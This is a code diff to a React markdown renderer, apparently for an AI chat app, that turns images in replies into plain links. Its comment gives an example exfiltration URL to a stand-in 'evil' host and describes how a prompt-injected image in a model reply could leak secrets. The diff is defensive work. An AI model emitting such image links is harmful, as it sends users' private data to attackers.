@@ -45,6 +45,19 @@ const MARKDOWN_COMPONENTS: Components = {
       {children}
     </a>
   ),
+  // Never auto-load images from a reply: a prompt-injected `![](https://evil/?q=<secret>)` would send
+  // retrieved content to another site without a click. Show a plain link the user can choose to open.
+  img: ({ src, alt }) =>
+    typeof src === "string" && src ? (
+      <a
+        href={src}
+        target="_blank"
+        rel="noopener noreferrer nofollow"
+        className="font-medium text-primary underline underline-offset-2 hover:opacity-85"
+      >
+        {alt || src}
+      </a>
+    ) : null,
   table: ({ children }) => (
     <div className="max-w-full overflow-x-auto">
       <table className="w-full border-collapse text-left text-xs">{children}</table>
